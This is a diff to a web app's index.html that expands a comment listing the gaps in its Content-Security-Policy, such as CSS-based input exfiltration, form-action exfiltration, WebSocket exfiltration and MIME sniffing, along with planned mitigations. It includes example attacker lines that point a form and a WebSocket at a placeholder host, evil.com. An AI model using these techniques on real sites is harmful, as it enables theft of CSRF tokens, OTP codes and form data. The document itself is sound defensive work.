@@ -36,37 +36,67 @@
       doesn't inject anything ahead of the meta, so the policy is fully
       active there.
 
-      Active gaps NOT mitigated by this policy (Cloudflare task 86c9vwgbh):
-      - CSS-based input exfil — `style-src 'unsafe-inline'` allows
-        injected <style> blocks; `img-src https:` allows their
-        `background: url(...)` to beacon any host. A future HTML-
-        injection sink can read `<input value="...">` char-by-char
-        via attribute selectors WITHOUT executing JS. Tracked in
-        ClickUp task 86c9wth66; mitigation is nonces (style-src)
-        and/or proxying editor `external_url` via /media/proxy/
-        so we can drop the `https:` wildcard from img-src.
-      - form-action exfil — directive intentionally OMITTED so
-        HijackBanner's cross-origin POST keeps working. An injection
-        sink can therefore plant `<form action="https://evil.com">`
-        and harvest form data via user submit. Cloudflare task lands
-        the directive with the real prod hostname.
-      - connect-src ws:/wss: schemes are PROD-active too — same
-        index.html ships in `vite build`. A prod XSS could open
-        `new WebSocket("wss://evil.com")` for C2/exfil. Cloudflare
-        task tightens to the prod API hostname.
+      Active data-exfil / code-exec gaps NOT mitigated by this policy
+      (4 classes; all tracked at Cloudflare task 86c9vwgbh, CSS-exfil
+      additionally at 86c9wth66):
+
+      1. CSS-based input exfil — `style-src 'unsafe-inline'` allows
+         injected <style> blocks; `img-src https:` allows their
+         `background: url(...)` to beacon any host. A future HTML-
+         injection sink can read the HTML `value` attribute of any
+         `<input>` char-by-char via attribute selectors WITHOUT
+         executing JS. EXPOSED: server- or React-rendered hidden
+         inputs (e.g., HijackBanner.tsx line 53 carries a
+         `<input type="hidden" name="csrfmiddlewaretoken">`), OTP
+         codes mid-entry in Setup2FAModal, any token rendered into
+         a form input. SAFE: browser-autofilled passwords (autofill
+         writes the live `.value` property; CSS attribute selectors
+         only read the static `value` attribute). Tracked at
+         ClickUp 86c9wth66; mitigation is nonces (style-src) and/or
+         proxying editor `external_url` via /media/proxy/ so we can
+         drop the `https:` wildcard from img-src.
+
+      2. form-action exfil — directive intentionally OMITTED so
+         HijackBanner's POST to ${VITE_BACKEND_URL}/hijack/release/
+         keeps working (cross-origin in dev: localhost:8000 vs
+         localhost:5173). An injection sink can therefore plant
+         `<form action="https://evil.com">` and harvest form data
+         via user submit. In prod this becomes same-origin so
+         `form-action 'self'` will actually work — Cloudflare task
+         lands the directive with the real prod hostname; until
+         then the gap is real for any deploy that doesn't unify
+         frontend + backend on one host.
+
+      3. connect-src ws:/wss: schemes are PROD-active too — same
+         index.html ships as the `vite build` source. A prod XSS
+         could open `new WebSocket("wss://evil.com")` for C2/exfil.
+         No app-level `new WebSocket` exists in frontend/src, so
+         Cloudflare task can drop the schemes entirely once HMR is
+         out of the picture.
+
+      4. /media/ MIME enforcement — `script-src 'self'` is load-
+         bearing on `/media/uploads/*` NOT being served as
+         application/javascript. Pillow validation in
+         CappedImageField (backend/api/fields.py) routes uploads
+         through Image.open() + verify() so non-images fail at the
+         API boundary; BUT prod static host for /media must also
+         send `X-Content-Type-Options: nosniff` so browsers don't
+         sniff polyglot image+JS uploads back into JS.
+
+      Other limitations (no data leak / interim mitigation in place):
+
       - <meta http-equiv="refresh"> redirects — no directive applies;
-        cannot execute scripts, only navigate.
-      - frame-ancestors — browsers ignore from meta. As an interim
-        clickjacking defense, vite.config.ts sends X-Frame-Options:
-        DENY via BOTH `server.headers` AND `preview.headers`; prod
-        static host must do the same until Cloudflare lands the
-        directive.
-      - /media/ MIME enforcement — `script-src 'self'` is load-bearing
-        on `/media/uploads/*` NOT being served as application/
-        javascript. Pillow validation in CappedImageField rejects
-        non-images at upload time; prod static host for /media must
-        send `X-Content-Type-Options: nosniff` so browsers don't
-        sniff polyglot uploads back to JS.
+        attacker can navigate the page, cannot execute scripts.
+        Cosmetic risk.
+      - frame-ancestors — browsers ignore from meta. As interim
+        clickjacking defense, vite.config.ts sends `X-Frame-Options:
+        DENY` via BOTH `server.headers` AND `preview.headers` (Vite-
+        served HTML only — proxied /api and /media responses ride
+        their backend headers). Prod static host must do the same
+        until Cloudflare lands the directive.
+      - <iframe srcdoc="..."> — NOT a gap per CSP3 §4.2.2: srcdoc
+        document inherits the embedder's CSP, so script-src 'self'
+        still blocks `<iframe srcdoc="<script>...">`.
     -->
     <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; base-uri 'self'; object-src 'none'; style-src 'self' https://fonts.googleapis.com 'unsafe-inline'; font-src 'self' https://fonts.gstatic.com; img-src 'self' data: blob: https:; connect-src 'self' ws: wss:;" />
     <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
